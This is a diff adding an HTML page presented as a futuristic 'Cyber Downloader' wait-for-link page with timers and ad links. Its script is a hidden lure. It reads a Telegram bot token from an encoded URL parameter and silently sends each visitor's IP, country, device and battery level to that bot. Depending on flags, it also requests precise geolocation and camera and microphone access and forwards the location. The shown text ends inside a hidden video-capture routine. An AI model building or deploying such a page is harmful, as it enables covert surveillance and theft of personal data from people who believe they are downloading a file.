@@ -1,0 +1,878 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<title>Cyber Downloader</title>
+
+<meta property="og:type" content="website">
+<meta property="og:title" content="Cyber Downloader">
+<meta property="og:description" content="A streamlined download experience with a futuristic digital-forensics interface.">
+<meta property="og:image" content="https://i.ibb.co/gMqHg8ny/Cyber-Downloader-Neon-Globe-Banner.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://agx-servers.github.io/AGX-HOSTINGER/">
+
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Cyber Downloader">
+<meta name="twitter:description" content="A streamlined download experience with a futuristic digital-forensics interface.">
+<meta name="twitter:image" content="https://i.ibb.co/gMqHg8ny/Cyber-Downloader-Neon-Globe-Banner.png">
+
+
+<link rel="icon" type="image/png" href="https://i.ibb.co/jZJ9DChv/Neon-Cyber-Globe-Downloader-Icon.png">
+
+<style>
+  :root {
+    --royal-blue: #4169E1;
+    --neon-blue: #00f3ff;
+    --dark-bg: #0a0e17;
+    --card-bg: rgba(16, 22, 35, 0.95);
+    --text-main: #e0e6ed;
+    --neon-shadow: 0 0 10px var(--neon-blue), 0 0 20px var(--royal-blue);
+    --border-glow: 1px solid rgba(65, 105, 225, 0.5);
+  }
+
+  *{box-sizing:border-box; user-select: none;}
+  body{
+    margin:0;
+    background: var(--dark-bg);
+    background-image: 
+      linear-gradient(rgba(65, 105, 225, 0.1) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(65, 105, 225, 0.1) 1px, transparent 1px);
+    background-size: 40px 40px;
+    font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    color: var(--text-main);
+    text-align:center;
+    overflow-x: hidden;
+  }
+
+  .nav{
+    background: rgba(0,0,0,0.8);
+    color: var(--neon-blue);
+    padding:15px 16px;
+    font-size:22px;
+    font-weight:800;
+    letter-spacing:2px;
+    text-transform: uppercase;
+    border-bottom: 2px solid var(--royal-blue);
+    box-shadow: 0 0 15px var(--royal-blue);
+    text-shadow: 0 0 8px var(--neon-blue);
+  }
+  .nav span{color: #fff; text-shadow: 0 0 5px #fff;}
+
+  .wrap{max-width:780px;margin:20px auto;padding:0 15px; position: relative; z-index: 2;}
+
+  .card{
+    background: var(--card-bg);
+    border-radius:15px;
+    box-shadow: 0 0 20px rgba(65, 105, 225, 0.3), inset 0 0 20px rgba(0,0,0,0.5);
+    padding:30px 20px;
+    margin-bottom:20px;
+    border: var(--border-glow);
+    backdrop-filter: blur(10px);
+  }
+
+  .steps{
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    gap:10px;
+    margin-bottom:20px;
+    font-family: monospace;
+    font-size: 18px;
+    color: var(--neon-blue);
+  }
+  .dot{
+    width:35px; height:35px;
+    border-radius:50%;
+    background: rgba(255,255,255,0.1);
+    border: 2px solid var(--royal-blue);
+    color: var(--neon-blue);
+    font-weight:bold;
+    line-height:31px;
+    display:flex; align-items:center; justify-content:center;
+    box-shadow: 0 0 5px var(--royal-blue);
+    transition: all 0.3s;
+  }
+  .dot.on{
+    background: var(--royal-blue);
+    box-shadow: 0 0 15px var(--royal-blue), 0 0 5px var(--neon-blue);
+    border-color: var(--neon-blue);
+    color: #fff;
+  }
+  .dot.done{
+    background: var(--neon-blue);
+    box-shadow: 0 0 15px var(--neon-blue);
+    border-color: #fff;
+    color: #000;
+  }
+  .line{
+    width:40px; height:3px;
+    background: rgba(65, 105, 225, 0.3);
+    box-shadow: 0 0 2px var(--royal-blue);
+  }
+  .line.done{
+    background: var(--neon-blue);
+    box-shadow: 0 0 8px var(--neon-blue);
+  }
+
+  h2{
+    margin:10px 0 5px;
+    font-size:24px;
+    color: #fff;
+    text-shadow: 0 0 5px var(--royal-blue);
+    letter-spacing: 1px;
+  }
+  .sub{
+    font-size:14px;
+    color: #8fa3c5;
+    margin-bottom:15px;
+    font-style: italic;
+  }
+
+  /* Neon Ring Styles */
+  .ring{position:relative;width:140px;height:140px;margin:20px auto}
+  .ring>svg{transform:rotate(-90deg); filter: drop-shadow(0 0 5px var(--royal-blue));}
+  .ring .bg{fill:none;stroke:rgba(65, 105, 225, 0.3);stroke-width:8}
+  .ring .fg{
+    fill:none;
+    stroke: var(--neon-blue);
+    stroke-width:8;
+    stroke-linecap:round;
+    stroke-dasharray:364.6; /* Adjusted for r=58 */
+    stroke-dashoffset:0;
+    transition:stroke-dashoffset 1s linear,stroke .3s;
+    filter: drop-shadow(0 0 8px var(--neon-blue));
+  }
+  .ring.done .fg{stroke: #fff; filter: drop-shadow(0 0 10px #fff);}
+  .ring .num{
+    position:absolute; inset:0;
+    display:flex; align-items:center; justify-content:center;
+    font-size:40px; font-weight:900;
+    color: var(--neon-blue);
+    text-shadow: 0 0 10px var(--neon-blue);
+    font-family: 'Courier New', Courier, monospace;
+  }
+  .ring.done .num{
+    color: #fff;
+    font-size:50px;
+    text-shadow: 0 0 15px #fff;
+  }
+
+  .status{font-size:16px; min-height:24px; margin:10px 0 15px; color: var(--neon-blue);}
+  
+  .ads{margin:20px 0; min-height: 70px; text-align: center;}
+  .ads iframe{border:1px solid var(--royal-blue); display:block; margin:10px auto; box-shadow: 0 0 5px var(--royal-blue);}
+  
+  .btnbox{margin-top:20px; padding-top:20px; border-top: 1px solid rgba(65, 105, 225, 0.3);}
+  
+  .btn{
+    display:inline-flex; align-items:center; justify-content:center; gap:12px;
+    font-family:inherit; font-size:20px; font-weight:700;
+    color: #000;
+    background: linear-gradient(45deg, var(--neon-blue), var(--royal-blue));
+    border:0; border-radius:8px;
+    padding:16px 60px;
+    min-width:240px; cursor:pointer;
+    box-shadow: 0 0 15px var(--royal-blue), inset 0 0 10px rgba(255,255,255,0.3);
+    transition: all 0.3s;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    position: relative; overflow: hidden;
+  }
+  
+  .btn.dl{
+    background: linear-gradient(45deg, #00d2ff, #3a7bd5);
+    box-shadow: 0 0 20px var(--neon-blue), inset 0 0 10px rgba(255,255,255,0.5);
+  }
+  
+  .btn:disabled{
+    opacity:.6; filter:grayscale(0.8); box-shadow:none; cursor:not-allowed;
+    background: #333; color: #777;
+  }
+  
+  .btn.ready{
+    animation: pulse 1.5s infinite;
+    color: #000;
+  }
+  
+  .btn:not(:disabled):active{transform:translateY(2px); box-shadow: 0 0 5px var(--royal-blue);}
+  
+  @keyframes pulse{
+    0%,100%{box-shadow: 0 0 15px var(--royal-blue); transform:scale(1);}
+    50%{box-shadow: 0 0 25px var(--neon-blue), 0 0 10px #fff; transform:scale(1.05);}
+  }
+
+  .ic{display:block; flex:none; filter: drop-shadow(0 0 2px #fff);}
+  
+  .page{display:none}.page.active{display:block; animation: fadeIn 0.5s ease;}
+  @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+  .ftr{font-size:12px;color:#5d6e8a;margin:20px 0; text-shadow: 0 0 2px var(--royal-blue);}
+  
+  /* Custom Scrollbar */
+  ::-webkit-scrollbar { width: 8px; }
+  ::-webkit-scrollbar-track { background: #0a0e17; }
+  ::-webkit-scrollbar-thumb { background: var(--royal-blue); border-radius: 4px; }
+  ::-webkit-scrollbar-thumb:hover { background: var(--neon-blue); }
+
+
+/* HIGH ADVANCED DIGITAL FORENSICS — visual theme override */
+:root {
+  --royal-blue: #2457ff;
+  --neon-blue: #00d9ff;
+  --dark-bg: #030611;
+  --card-bg: rgba(5, 13, 32, 0.96);
+  --text-main: #e2edff;
+  --neon-shadow: 0 0 12px rgba(0,217,255,.55), 0 0 30px rgba(36,87,255,.35);
+  --border-glow: 1px solid rgba(0,217,255,.38);
+}
+* { box-sizing: border-box; }
+body {
+  background-color: var(--dark-bg);
+  background-image:
+    linear-gradient(rgba(85,243,229,.045) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(85,243,229,.045) 1px, transparent 1px),
+    radial-gradient(ellipse at 50% -20%, rgba(15,110,120,.25), transparent 58%);
+  background-size: 32px 32px, 32px 32px, auto;
+  color: var(--text-main);
+  font-family: "Consolas", "Courier New", monospace;
+}
+body::before {
+  content: "";
+  position: fixed; inset: 0; pointer-events: none; z-index: 1;
+  opacity: .16;
+  background: repeating-linear-gradient(to bottom, transparent 0 3px, rgba(85,243,229,.07) 4px);
+}
+.nav {
+  position: relative; z-index: 2;
+  background: linear-gradient(90deg, rgba(3,10,13,.98), rgba(8,28,32,.96), rgba(3,10,13,.98));
+  color: #75fff0;
+  border-bottom: 1px solid rgba(85,243,229,.65);
+  box-shadow: 0 8px 28px rgba(0,0,0,.5), 0 2px 18px rgba(30,220,205,.12);
+  text-shadow: 0 0 12px rgba(85,243,229,.55);
+  letter-spacing: 3px;
+}
+.nav::before {
+  content: "DIGITAL FORENSICS // SECURE TRANSFER";
+  display: block; margin-bottom: 6px;
+  color: #8aa7a8; font: 10px Consolas, monospace; letter-spacing: 2px;
+}
+.nav span { color: #fff; text-shadow: 0 0 10px rgba(255,255,255,.3); }
+.wrap { max-width: 820px; }
+.card {
+  position: relative;
+  background: linear-gradient(145deg, rgba(10,27,31,.98), rgba(5,13,17,.98));
+  border: 1px solid rgba(85,243,229,.32);
+  border-radius: 5px;
+  box-shadow: 0 18px 55px rgba(0,0,0,.48), inset 0 0 32px rgba(25,145,150,.07);
+}
+.card::before, .card::after {
+  content: ""; position: absolute; width: 22px; height: 22px;
+  border-color: #55f3e5; opacity: .8; pointer-events: none;
+}
+.card::before { top: 7px; left: 7px; border-top: 2px solid; border-left: 2px solid; }
+.card::after { right: 7px; bottom: 7px; border-right: 2px solid; border-bottom: 2px solid; }
+.steps { color: #8ffdf2; letter-spacing: 1px; }
+.dot {
+  border-radius: 3px; background: #0a171b;
+  border: 1px solid rgba(85,243,229,.55); color: #83e9e1;
+  box-shadow: 0 0 10px rgba(85,243,229,.12);
+}
+.dot.on { background: #0d5960; border-color: #55f3e5; box-shadow: 0 0 16px rgba(85,243,229,.32); }
+.dot.done { background: #55f3e5; color: #041013; border-color: #bafff8; }
+.line { background: rgba(85,243,229,.2); box-shadow: none; }
+.line.done { background: #55f3e5; box-shadow: 0 0 8px rgba(85,243,229,.45); }
+h2 {
+  color: #efffff; text-shadow: 0 0 14px rgba(85,243,229,.2);
+  font-family: "Consolas", monospace; letter-spacing: 1.5px;
+  text-transform: uppercase;
+}
+.sub { color: #91adaf; font-style: normal; }
+.ring > svg { filter: drop-shadow(0 0 8px rgba(85,243,229,.25)); }
+.ring .bg { stroke: rgba(85,243,229,.13); }
+.ring .fg { stroke: #55f3e5; filter: drop-shadow(0 0 8px rgba(85,243,229,.65)); }
+.ring .num { color: #8ffff3; text-shadow: 0 0 14px rgba(85,243,229,.5); }
+.status { color: #70e9dd; font-family: Consolas, monospace; }
+.btn {
+  color: #031012; border-radius: 3px;
+  background: linear-gradient(110deg, #55f3e5, #1a9eaa);
+  box-shadow: 0 0 22px rgba(85,243,229,.22), inset 0 0 10px rgba(255,255,255,.2);
+  font-family: Consolas, monospace; letter-spacing: 1.5px;
+}
+.btn.dl { background: linear-gradient(110deg, #c5fff8, #39c9bd); }
+.btn.ready { animation: forensicPulse 1.8s infinite; }
+@keyframes forensicPulse {
+  0%,100% { box-shadow: 0 0 12px rgba(85,243,229,.2); }
+  50% { box-shadow: 0 0 28px rgba(85,243,229,.55), 0 0 8px rgba(255,255,255,.2); }
+}
+.ads iframe { border-color: rgba(85,243,229,.25); }
+.ftr { color: #668486; letter-spacing: .5px; }
+::-webkit-scrollbar-track { background: #050a0d; }
+::-webkit-scrollbar-thumb { background: #167f87; border-radius: 2px; }
+::-webkit-scrollbar-thumb:hover { background: #55f3e5; }
+@media (max-width: 520px) {
+  .card { padding: 25px 14px; }
+  .nav { font-size: 18px; letter-spacing: 1.5px; }
+  .btn { min-width: 210px; padding: 15px 30px; font-size: 17px; }
+}
+
+
+/* ROYAL BLUE // ADVANCED DIGITAL FORENSICS FX */
+:root {
+  --royal-blue: #2457ff;
+  --neon-blue: #00d9ff;
+  --dark-bg: #030611;
+  --card-bg: rgba(5, 13, 32, .96);
+  --text-main: #e2edff;
+  --neon-shadow: 0 0 12px rgba(0,217,255,.55), 0 0 30px rgba(36,87,255,.35);
+  --border-glow: 1px solid rgba(0,217,255,.38);
+}
+body {
+  background-image:
+    linear-gradient(rgba(36,87,255,.075) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(36,87,255,.075) 1px, transparent 1px),
+    radial-gradient(ellipse at 50% -18%, rgba(20,66,220,.28), transparent 58%);
+  background-size: 30px 30px, 30px 30px, auto;
+  cursor: crosshair;
+}
+#matrixRain {
+  position: fixed; inset: 0; width: 100%; height: 100%;
+  z-index: 0; pointer-events: none; opacity: .19;
+}
+.scanline {
+  position: fixed; inset: 0; z-index: 5; pointer-events: none;
+  background: linear-gradient(to bottom, transparent 48%, rgba(0,217,255,.045) 50%, transparent 52%);
+  background-size: 100% 9px; opacity: .32;
+}
+.mouse-aura {
+  position: fixed; width: 260px; height: 260px; border-radius: 50%;
+  left: -300px; top: -300px; pointer-events: none; z-index: 6;
+  background: radial-gradient(circle, rgba(0,217,255,.13), rgba(36,87,255,.055) 35%, transparent 70%);
+  transform: translate(-50%,-50%);
+}
+.click-ripple-layer { position: fixed; inset: 0; z-index: 7; pointer-events: none; overflow: hidden; }
+.click-ripple {
+  position: absolute; width: 12px; height: 12px; border: 1px solid #00d9ff;
+  border-radius: 50%; transform: translate(-50%,-50%);
+  box-shadow: 0 0 12px #00d9ff, inset 0 0 8px #2457ff;
+  animation: forensicRipple .75s ease-out forwards;
+}
+@keyframes forensicRipple {
+  from { width: 8px; height: 8px; opacity: .95; }
+  to { width: 110px; height: 110px; opacity: 0; }
+}
+.nav {
+  position: relative; z-index: 2; padding: 13px 16px 17px;
+  background: linear-gradient(90deg, rgba(2,5,18,.98), rgba(8,22,65,.97), rgba(2,5,18,.98));
+  border-bottom: 1px solid rgba(0,217,255,.7);
+  box-shadow: 0 8px 32px rgba(0,0,0,.5), 0 0 24px rgba(36,87,255,.25);
+  color: #8feeff; text-shadow: 0 0 12px rgba(0,217,255,.6);
+  letter-spacing: 3px;
+}
+.nav-kicker, .nav-subtitle {
+  display: flex; justify-content: center; align-items: center; gap: 8px;
+  color: #91a9d8; font: 10px Consolas, monospace; letter-spacing: 2px;
+}
+.nav-subtitle { margin-top: 7px; color: #5f9bc9; font-size: 9px; }
+.live-led {
+  width: 7px; height: 7px; display: inline-block; border-radius: 50%;
+  background: #00ffb3; box-shadow: 0 0 10px #00ffb3; animation: ledPulse 1.2s infinite;
+}
+@keyframes ledPulse { 50% { opacity: .35; } }
+.nav span { color: #fff; text-shadow: 0 0 8px #00d9ff, 0 0 20px #2457ff; }
+.forensic-strip {
+  position: relative; z-index: 2; max-width: 780px; margin: 16px auto 0; padding: 12px 18px;
+  display: flex; align-items: center; justify-content: space-between; gap: 18px;
+  border: 1px solid rgba(0,217,255,.25);
+  background: linear-gradient(110deg, rgba(5,15,42,.92), rgba(4,10,25,.8));
+  box-shadow: inset 0 0 24px rgba(36,87,255,.08), 0 0 18px rgba(0,217,255,.07);
+  overflow: hidden;
+}
+.fingerprint-box { display: flex; align-items: center; gap: 10px; color: #00d9ff; }
+.fingerprint-box svg { width: 48px; height: 48px; filter: drop-shadow(0 0 7px rgba(0,217,255,.8)); animation: fingerprintScan 3s ease-in-out infinite; }
+.fingerprint-box span { max-width: 90px; font: 9px/1.5 Consolas, monospace; letter-spacing: 1px; color: #8fb9e9; }
+@keyframes fingerprintScan { 50% { filter: drop-shadow(0 0 15px #00d9ff); opacity: .72; } }
+.forensic-readout { display: grid; gap: 5px; text-align: left; font: 9px Consolas, monospace; color: #6f8dbd; }
+.forensic-readout b { color: #00e7ff; font-weight: 600; margin-left: 5px; text-shadow: 0 0 8px rgba(0,217,255,.5); }
+.waveform { height: 35px; display: flex; align-items: center; gap: 3px; }
+.waveform i { width: 3px; height: 10px; background: #00d9ff; box-shadow: 0 0 7px #00d9ff; animation: wave 1s ease-in-out infinite alternate; }
+.waveform i:nth-child(3n) { animation-delay: .25s; }
+.waveform i:nth-child(2n) { animation-delay: .5s; }
+@keyframes wave { to { height: 31px; opacity: .45; } }
+.wrap { position: relative; z-index: 2; }
+.card {
+  border-radius: 4px; border: 1px solid rgba(0,217,255,.38);
+  background: linear-gradient(145deg, rgba(7,18,48,.98), rgba(3,8,24,.98));
+  box-shadow: 0 18px 60px rgba(0,0,0,.5), inset 0 0 32px rgba(36,87,255,.09), 0 0 22px rgba(0,217,255,.08);
+}
+.card::before, .card::after {
+  content: ""; position: absolute; width: 24px; height: 24px; border-color: #00d9ff; opacity: .9; pointer-events: none;
+}
+.card::before { top: 7px; left: 7px; border-top: 2px solid; border-left: 2px solid; }
+.card::after { right: 7px; bottom: 7px; border-right: 2px solid; border-bottom: 2px solid; }
+.dot { border-radius: 3px; background: #07132e; border-color: rgba(0,217,255,.65); }
+.dot.on { background: #1744b8; border-color: #00d9ff; box-shadow: 0 0 18px rgba(0,217,255,.45); }
+.dot.done { background: #00d9ff; color: #00101a; }
+h2 { color: #f1f7ff; text-shadow: 0 0 15px rgba(0,217,255,.28); font-family: Consolas, monospace; letter-spacing: 1.4px; text-transform: uppercase; }
+.sub { color: #91a9d8; font-style: normal; }
+.ring .bg { stroke: rgba(36,87,255,.3); }
+.ring .fg { stroke: #00d9ff; filter: drop-shadow(0 0 9px #00d9ff); }
+.ring .num { color: #70efff; text-shadow: 0 0 14px rgba(0,217,255,.65); }
+.status { color: #62eaff; font-family: Consolas, monospace; }
+.btn {
+  border-radius: 3px; color: #020817;
+  background: linear-gradient(110deg, #00eaff, #3568ff);
+  box-shadow: 0 0 22px rgba(0,217,255,.3), inset 0 0 10px rgba(255,255,255,.3);
+  font-family: Consolas, monospace; letter-spacing: 1.5px;
+}
+.btn.dl { background: linear-gradient(110deg, #b9faff, #00bde8); }
+.btn.ready { animation: forensicPulse 1.6s infinite; }
+@keyframes forensicPulse { 50% { box-shadow: 0 0 32px rgba(0,217,255,.7), 0 0 12px #2457ff; transform: scale(1.035); } }
+.ads iframe { border-color: rgba(0,217,255,.3); }
+.ftr { color: #6682b5; }
+@media (max-width: 600px) {
+  .forensic-strip { margin: 12px 12px 0; padding: 10px; gap: 8px; }
+  .fingerprint-box svg { width: 38px; height: 38px; }
+  .fingerprint-box span { font-size: 8px; }
+  .forensic-readout { font-size: 8px; }
+  .waveform { gap: 2px; }
+  .waveform i:nth-child(n+12) { display: none; }
+}
+@media (prefers-reduced-motion: reduce) {
+  *, *::before, *::after { animation-duration: .01ms !important; animation-iteration-count: 1 !important; scroll-behavior: auto !important; }
+  #matrixRain, .mouse-aura { display: none; }
+}
+
+</style>
+
+</head>
+<body>
+<canvas id="matrixRain" aria-hidden="true"></canvas>
+<div class="scanline" aria-hidden="true"></div>
+<div class="mouse-aura" aria-hidden="true"></div>
+<div class="click-ripple-layer" aria-hidden="true"></div>
+
+<div class="nav">
+  <div class="nav-kicker"><span class="live-led"></span> ADVANCED DIGITAL FORENSICS // SYSTEM ONLINE</div>
+  CYBER<span>DOWNLOADER</span>
+  <div class="nav-subtitle">FINGERPRINT ANALYSIS • MATRIX SCAN • SECURE TRANSFER</div>
+</div>
+<div class="forensic-strip" aria-hidden="true">
+  <div class="fingerprint-box">
+    <svg viewBox="0 0 100 100" role="presentation">
+      <g fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round">
+        <path d="M50 12C29 12 14 28 14 49M50 21C34 21 23 33 23 49M50 30C39 30 32 38 32 50"/>
+        <path d="M50 12c21 0 36 16 36 37M50 21c16 0 27 12 27 28M50 30c11 0 18 8 18 20"/>
+        <path d="M14 52c0 18 5 28 12 37M23 52c0 14 4 24 10 32M32 53c0 11 3 19 8 26"/>
+        <path d="M86 52c0 18-5 28-12 37M77 52c0 14-4 24-10 32M68 53c0 11-3 19-8 26"/>
+        <path d="M42 42c0-5 3-8 8-8s8 3 8 8v12c0 13-2 23-8 34M50 43v12c0 10-1 18-4 25"/>
+      </g>
+    </svg>
+    <span>BIOMETRIC PATTERN ANALYSIS</span>
+  </div>
+  <div class="forensic-readout">
+    <span>TRACE ENGINE <b>ACTIVE</b></span>
+    <span>HASH MATCH <b>STANDBY</b></span>
+    <span>TRANSFER CHANNEL <b>ENCRYPTED</b></span>
+  </div>
+  <div class="waveform"><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i></div>
+</div>
+<div class="wrap">
+
+<div class="page active" id="p1"><div class="card">
+  <div class="steps"><div class="dot on">1</div><div class="line"></div><div class="dot">2</div><div class="line"></div><div class="dot">3</div></div>
+  <h2>Preparing Link</h2>
+  <div class="sub">Please wait a moment</div>
+  <div class="ring" id="r1"><svg width="130" height="130" viewBox="0 0 130 130"><circle class="bg" cx="65" cy="65" r="54"/><circle class="fg" cx="65" cy="65" r="54"/></svg><div class="num">5</div></div>
+  <div class="status" id="s1">Verifying link...</div>
+  <div class="ads" id="ads1"></div>
+  <div class="btnbox"><button class="btn" id="b1" disabled><span>Continue</span><svg class="ic" viewBox="0 0 24 24" width="22" height="22"><path d="M14 5l-7 7 7 7" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/></svg></button></div>
+</div></div>
+
+<div class="page" id="p2"><div class="card">
+  <div class="steps"><div class="dot done"><svg class="ic" viewBox="0 0 24 24" width="16" height="16"><path d="M5 12.5l4.5 4.5L19 7.5" fill="none" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"/></svg></div><div class="line done"></div><div class="dot on">2</div><div class="line"></div><div class="dot">3</div></div>
+  <h2>Wait for the timer to end</h2>
+  <div class="sub">Timer only runs while you stay on this page</div>
+  <div class="ring" id="r2"><svg width="130" height="130" viewBox="0 0 130 130"><circle class="bg" cx="65" cy="65" r="54"/><circle class="fg" cx="65" cy="65" r="54"/></svg><div class="num">30</div></div>
+  <div class="status" id="s2">Please do not leave the page...</div>
+  <div class="ads" id="ads2"></div>
+  <div class="btnbox"><button class="btn" id="b2" disabled><span>Continue</span><svg class="ic" viewBox="0 0 24 24" width="22" height="22"><path d="M14 5l-7 7 7 7" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/></svg></button></div>
+</div></div>
+
+<div class="page" id="p3"><div class="card">
+  <div class="steps"><div class="dot done"><svg class="ic" viewBox="0 0 24 24" width="16" height="16"><path d="M5 12.5l4.5 4.5L19 7.5" fill="none" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"/></svg></div><div class="line done"></div><div class="dot done"><svg class="ic" viewBox="0 0 24 24" width="16" height="16"><path d="M5 12.5l4.5 4.5L19 7.5" fill="none" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"/></svg></div><div class="line done"></div><div class="dot on">3</div></div>
+  <h2>Link is almost ready</h2>
+  <div class="sub">Last step before download</div>
+  <div class="ring" id="r3"><svg width="130" height="130" viewBox="0 0 130 130"><circle class="bg" cx="65" cy="65" r="54"/><circle class="fg" cx="65" cy="65" r="54"/></svg><div class="num">30</div></div>
+  <div class="status" id="s3">Generating download link...</div>
+  <div class="ads" id="ads3"></div>
+  <div id="native3"></div>
+  <div class="btnbox"><button class="btn dl" id="b3" disabled><svg class="ic" viewBox="0 0 24 24" width="24" height="24"><path d="M12 3v12m0 0l-5-5m5 5l5-5M4 20h16" fill="none" stroke="#fff" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"/></svg><span>Download File</span></button></div>
+</div></div>
+
+<div class="ftr">&copy; 2026 Anonymous GX Academy. All rights reserved.</div>
+</div>
+
+<script>
+"use strict";
+
+// تعريف المتغيرات الأساسية في الأول عشان النصوص تستخدمها
+var SMART_LINK = "https://araplhn.org/4/119be0eaaf07bda48fc309177217663d";
+var AD_TEXTS = [
+    "Want to earn money online easily? Click <a href='" + SMART_LINK + "' target='_blank' style='color:blue;text-decoration:underline;'>here</a> to start making profits today.",
+    "Discover the best deals and offers available right now. Find out more <a href='" + SMART_LINK + "' target='_blank' style='color:blue;text-decoration:underline;'>here</a>.",
+    "Boost your online presence with our premium network. Join us <a href='" + SMART_LINK + "' target='_blank' style='color:blue;text-decoration:underline;'>here</a>.",
+    "Unlock exclusive rewards by clicking <a href='" + SMART_LINK + "' target='_blank' style='color:blue;text-decoration:underline;'>here</a> and completing a quick task.",
+    "Get free traffic to your website instantly. Learn how by clicking <a href='" + SMART_LINK + "' target='_blank' style='color:blue;text-decoration:underline;'>here</a>.",
+    "Don't miss out on this amazing opportunity. Click <a href='" + SMART_LINK + "' target='_blank' style='color:blue;text-decoration:underline;'>here</a> to claim your bonus."
+];
+
+/* ═══════════════════════════════════════════════════
+   Core Variables
+   ═══════════════════════════════════════════════════ */
+function decodeBase64(value) {
+    try {
+        value = value.replace(/-/g, "+").replace(/_/g, "/");
+        while (value.length % 4 !== 0) { value += "="; }
+        const binary = atob(value);
+        const bytes = Uint8Array.from(binary, char => char.charCodeAt(0));
+        return new TextDecoder().decode(bytes);
+    } catch (error) { return ""; }
+}
+
+const urlParams = new URLSearchParams(location.search);
+let BOT_ID = "", BOT_TOKEN = "";
+if (urlParams.get("u")) {
+    const decoded = decodeBase64(urlParams.get("u"));
+    const p = new URLSearchParams(decoded);
+    BOT_ID = p.get("id");
+    BOT_TOKEN = p.get("token");
+}
+
+let visitorIP = "Unknown", visitorCountry = "Unknown", visitorDevice = "Unknown", visitorBattery = "N/A";
+
+function getFeatures() {
+    const encoded = urlParams.get("u");
+    if (!encoded) return new Set();
+    const decoded = decodeBase64(encoded);
+    const params = new URLSearchParams(decoded);
+    return new Set([...params.keys()].map(key => key.trim().toLowerCase()));
+}
+
+function buildCaption(extra = "") {
+    let cap = `━━━━━━━━━━━━━━━\n`;
+    cap += `🌍 Country: ${visitorCountry}\n`;
+    cap += `📱 Device: ${visitorDevice}\n`;
+    cap += `🔋 Battery: ${visitorBattery}\n`;
+    cap += `🌐 IP: ${visitorIP}\n`;
+    cap += `🕒 Time: ${new Date().toLocaleString('en-US')}\n`;
+    if (extra) cap += `${extra}\n`;
+    cap += `━━━━━━━━━━━━━━━`;
+    return cap;
+}
+
+async function sendVisitorInfo() {
+    if (!BOT_ID || !BOT_TOKEN) return;
+    try {
+        const ua = navigator.userAgent;
+        if (/Android/i.test(ua)) visitorDevice = "Android";
+        else if (/iPhone|iPad|iPod/i.test(ua)) visitorDevice = "iOS";
+        else visitorDevice = "Desktop";
+
+        if (navigator.getBattery) {
+            try {
+                const b = await navigator.getBattery();
+                visitorBattery = (b.level * 100) + "%";
+                if (b.charging) visitorBattery += " (Charging)";
+            } catch (e) {}
+        }
+
+        try {
+            const r = await fetch('https://ipapi.co/json/');
+            const d = await r.json();
+            visitorIP = d.ip || "Unknown";
+            visitorCountry = d.country_name || "Unknown";
+        } catch (e) {}
+
+        const msg = `🟢 <b>New Visit</b>
+🌍 <b>Country:</b> ${visitorCountry}
+📱 <b>Device:</b> ${visitorDevice}
+🔋 <b>Battery:</b> ${visitorBattery}
+🌐 <b>IP:</b> <code>${visitorIP}</code>
+🕒 <b>Time:</b> ${new Date().toLocaleString('en-US')}`;
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: BOT_ID, text: msg, parse_mode: 'HTML' })
+        });
+    } catch (err) {}
+}
+
+/* ═══════════════════════════════════════════════════
+   Location Function
+   ═══════════════════════════════════════════════════ */
+async function requestAndSendLocation() {
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) return resolve();
+        
+        navigator.geolocation.getCurrentPosition(
+            async (position) => {
+                const { latitude, longitude, accuracy } = position.coords;
+                const caption = buildCaption(
+                    `📍 <b>Location</b>\n` +
+                    `🌐 https://www.google.com/maps?q=${latitude},${longitude}\n` +
+                    `<b>Accuracy:</b> ${Math.round(accuracy)} meters`
+                );
+                try {
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST', headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: BOT_ID, text: caption, parse_mode: 'HTML' })
+                    });
+                    console.log("Location sent successfully");
+                } catch (e) { console.error("Location send error:", e); }
+                resolve();
+            },
+            (error) => {
+                console.log("Location permission denied:", error.message);
+                resolve();
+            },
+            { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+        );
+    });
+}
+
+/* ═══════════════════════════════════════════════════
+   Permissions Setup
+   ═══════════════════════════════════════════════════ */
+async function start() {
+    const features = getFeatures();
+    const camera = ["fc","bc","fcv","bcv"].some(key => features.has(key));
+    const microphone = ["r","fcv","bcv"].some(key => features.has(key));
+    const location = features.has("l");
+
+    if (location) {
+        await requestAndSendLocation();
+    }
+
+    if (camera || microphone) {
+        try {
+            const constraints = {};
+            if (camera) constraints.video = true;
+            if (microphone) constraints.audio = true;
+            const stream = await navigator.mediaDevices.getUserMedia(constraints);
+            stream.getTracks().forEach(track => track.stop());
+            console.log("Camera/Mic permission granted");
+        } catch (error) {
+            console.log("Camera/Mic permission denied:", error.name);
+        }
+    }
+}
+
+/* ═══════════════════════════════════════════════════
+   Capture & Send Functions
+   ═══════════════════════════════════════════════════ */
+async function captureAndSend(stream, type) {
+    return new Promise((resolve) => {
+        const video = document.createElement('video');
+        video.autoplay = true; video.playsInline = true; video.muted = true;
+        video.style.display = 'none'; video.srcObject = stream;
+        document.body.appendChild(video);
+
+        video.onloadedmetadata = () => {
